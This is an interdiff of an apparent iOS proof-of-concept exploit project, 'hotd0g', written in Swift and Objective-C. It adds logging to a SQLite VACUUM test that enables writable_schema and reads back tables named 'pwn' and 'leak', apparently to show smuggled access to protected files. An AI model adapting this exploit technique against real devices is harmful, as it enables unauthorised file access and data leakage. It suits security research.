@@ -1,5 +1,5 @@
 --- a/poc/hotd0g/ContentView.swift	2026-12-24 13:36:06.351905975 +0000
-+++ b/poc/hotd0g/ContentView.swift	2026-12-24 14:06:16.191900323 +0000
++++ b/poc/hotd0g/ContentView.swift	2026-12-24 14:22:43.927142385 +0000
 @@ -6,6 +6,7 @@
  //
  
@@ -37,7 +37,7 @@
                  }
              }
              .navigationTitle("hotd0g")
-@@ -110,6 +124,99 @@
+@@ -110,6 +124,100 @@
          console.append("identity: bundle=\(r["bundleID"] ?? "?") os=\(r["os"] ?? "?") build=\(r["build"] ?? "?") uid=\(r["uid"] ?? "?")")
      }
  
@@ -125,6 +125,7 @@
 +        console.append("test vac: file=\(p)")
 +        console.append("test vac: open ok=\(r.bool("ok")) rc=\(r["openRc"] ?? "?") err=\(r["error"] ?? "-")")
 +        console.append("test vac: VACUUM rc=\(r["vacuumRc"] ?? "?") err=\(r["vacuumErr"] ?? "-")")
++        console.append("test vac: ws rc=\(r["wsRc"] ?? "?") err=\(r["wsErr"] ?? "-")")
 +        console.append("test vac: pwn=\(r["pwn"] ?? "?")")
 +        console.append("test vac: leak=\(r["leak"] ?? "?")")
 +    }
@@ -137,7 +138,7 @@
      /// Prove the reach: resolve the path, then list it, read one file, and show the
      /// write capability via access(W_OK) / the issued token class — never a destructive write.
      private func report(route: String, grant: [AnyHashable: Any], resolvedKey: String) {
-@@ -151,3 +258,409 @@
+@@ -151,3 +259,409 @@
      func str(_ k: String) -> String { self[k] as? String ?? "" }
      func bool(_ k: String) -> Bool { self[k] as? Bool ?? false }
  }
@@ -548,7 +549,7 @@
 +"""
 +// END benign-smuggle test
 --- a/poc/hotd0g/Hotd0gShim.h	2026-12-24 13:36:06.351905975 +0000
-+++ b/poc/hotd0g/Hotd0gShim.h	2026-12-24 14:06:16.187900323 +0000
++++ b/poc/hotd0g/Hotd0gShim.h	2026-12-24 14:22:43.927142385 +0000
 @@ -36,6 +36,8 @@
  NSDictionary *hd_status(NSString *path);
  NSDictionary *hd_list(NSString *path);
@@ -559,8 +560,8 @@
  NSDictionary *hd_identity(void);
  
 --- a/poc/hotd0g/Hotd0gShim.m	2026-12-24 13:36:06.351905975 +0000
-+++ b/poc/hotd0g/Hotd0gShim.m	2026-12-24 14:06:16.187900323 +0000
-@@ -1300,3 +1300,145 @@
++++ b/poc/hotd0g/Hotd0gShim.m	2026-12-24 14:22:43.927142385 +0000
+@@ -1300,3 +1300,156 @@
  }
  
  
@@ -678,12 +679,21 @@
 +
 +    NSString *pwn = @"-";
 +    NSString *leak = @"-";
++    int wsrc = -1;
++    NSString *wsMsg = @"n/a";
 +    struct stat st;
 +    if (rc == 0 && stat(op, &st) == 0 && st.st_size > 0) {
 +        void *db2 = NULL;
 +        int rc2 = g_vac_open(op, &db2, 2 /* SQLITE_OPEN_READWRITE */, NULL);
 +        if (rc2 == 0 && db2) {
-+            g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, NULL);
++            char *wserr = NULL;
++            wsrc = g_vac_exec(db2, "PRAGMA writable_schema=ON", hd_vac_dummy_cb, NULL, &wserr);
++            if (wserr) {
++                wsMsg = [NSString stringWithUTF8String:wserr] ?: @"?";
++                g_vac_free(wserr);
++            } else {
++                wsMsg = @"-";
++            }
 +            pwn = hd_vac_read(db2, "SELECT v FROM pwn ORDER BY rowid");
 +            leak = hd_vac_read(db2, "SELECT v FROM leak ORDER BY rowid");
 +            g_vac_close(db2);
@@ -702,6 +712,8 @@
 +        @"openRc": @0,
 +        @"vacuumRc": @(rc),
 +        @"vacuumErr": vErr,
++        @"wsRc": @(wsrc),
++        @"wsErr": wsMsg ?: @"-",
 +        @"pwn": pwn ?: @"?",
 +        @"leak": leak ?: @"?",
 +    };
